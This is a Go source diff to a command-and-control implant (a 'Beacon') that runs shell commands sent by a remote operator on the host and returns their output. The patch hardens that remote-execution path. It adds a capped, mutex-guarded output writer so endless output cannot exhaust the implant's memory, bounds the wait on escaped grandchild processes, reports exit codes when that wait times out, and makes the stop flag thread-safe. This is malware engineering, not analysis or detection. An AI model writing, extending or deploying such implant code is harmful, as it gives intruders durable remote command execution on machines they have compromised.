@@ -13,6 +13,7 @@ import (
 	"path/filepath"
 	"sort"
 	"strings"
+	"sync"
 	"time"
 )
 
@@ -27,6 +28,12 @@ const (
 	maxFindHits   = 2000
 	taskTimeout   = 120 * time.Second
 )
+
+// shellWaitDelay bounds how long a finished command may still be waited
+// on for its output: a grandchild that escaped the process group can
+// hold the pipe open long after the command itself ended, and the wait
+// for it must not outlive the task by minutes.
+const shellWaitDelay = 5 * time.Second
 
 // errUnknownKind is the answer to a task kind this implant does not
 // know.  The operator has to see that the task did not run, so the
@@ -224,16 +231,29 @@ func (b *Beacon) taskShell(args map[string]any) Outcome {
 	ctx, cancel := context.WithTimeout(context.Background(), limit)
 	defer cancel()
 	cmd := shellCommand(ctx, cmdline)
-	out, err := cmd.CombinedOutput()
-	out, truncated := capOutput(out)
+	// The output is collected through a capped writer, not gathered
+	// whole and cut afterwards: a command that prints without pause
+	// would otherwise fill the implant's memory before the cut, and
+	// the cut is the whole reason the cap exists.
+	out := &cappedBuffer{limit: maxTaskOutput}
+	cmd.Stdout = out
+	cmd.Stderr = out
+	err := cmd.Run()
+	data, truncated := out.result()
 	if err != nil {
 		var exitErr *exec.ExitError
 		if errors.As(err, &exitErr) {
-			return Outcome{Code: exitErr.ExitCode(), Out: out, Extra: extraIf(truncated, "truncated", true)}
+			return Outcome{Code: exitErr.ExitCode(), Out: data, Extra: extraIf(truncated, "truncated", true)}
 		}
-		return Outcome{Code: 1, Out: out, Err: err.Error()}
+		if errors.Is(err, exec.ErrWaitDelay) && cmd.ProcessState != nil {
+			// The command itself finished; what outlived it held the
+			// output pipe past the grace.  Report the command's own
+			// exit code with the output that arrived.
+			return Outcome{Code: cmd.ProcessState.ExitCode(), Out: data, Extra: extraIf(truncated, "truncated", true)}
+		}
+		return Outcome{Code: 1, Out: data, Err: err.Error()}
 	}
-	return Outcome{Code: 0, Out: out, Extra: extraIf(truncated, "truncated", true)}
+	return Outcome{Code: 0, Out: data, Extra: extraIf(truncated, "truncated", true)}
 }
 
 // taskSysinfo describes the host the implant runs on.
@@ -499,7 +519,7 @@ func (b *Beacon) taskPing(args map[string]any) Outcome {
 // taskExit stops the implant.
 func (b *Beacon) taskExit(args map[string]any) Outcome {
 	reason := strOr(args, "reason", "the operator asked the implant to stop")
-	b.stop = true
+	b.stop.Store(true)
 	return Outcome{Code: 0, Out: []byte("stopping\n"), Extra: map[string]any{"reason": reason}}
 }
 
@@ -524,6 +544,45 @@ func capOutput(data []byte) ([]byte, bool) {
 		return data, false
 	}
 	return data[:maxTaskOutput], true
+}
+
+// cappedBuffer is a writer that keeps the first limit bytes and counts
+// what it dropped, so a command's output is bounded while it is
+// produced instead of after it filled the memory.
+type cappedBuffer struct {
+	// mu guards the buffer: stdout and stderr share one writer.
+	mu sync.Mutex
+	// buf is what was kept, never longer than the limit.
+	buf []byte
+	// limit is the most that is kept.
+	limit int
+	// overflow reports that bytes were dropped past the limit.
+	overflow bool
+}
+
+// Write keeps what fits and drops the rest, reporting the full length
+// as written so the command is never blocked on the pipe.
+func (c *cappedBuffer) Write(p []byte) (int, error) {
+	c.mu.Lock()
+	defer c.mu.Unlock()
+	if room := c.limit - len(c.buf); room > 0 {
+		if len(p) <= room {
+			c.buf = append(c.buf, p...)
+		} else {
+			c.buf = append(c.buf, p[:room]...)
+			c.overflow = true
+		}
+	} else if len(p) > 0 {
+		c.overflow = true
+	}
+	return len(p), nil
+}
+
+// result is the kept output and whether anything was dropped.
+func (c *cappedBuffer) result() ([]byte, bool) {
+	c.mu.Lock()
+	defer c.mu.Unlock()
+	return c.buf, c.overflow
 }
 
 // extraIf builds the extra fields of an outcome when the condition holds.
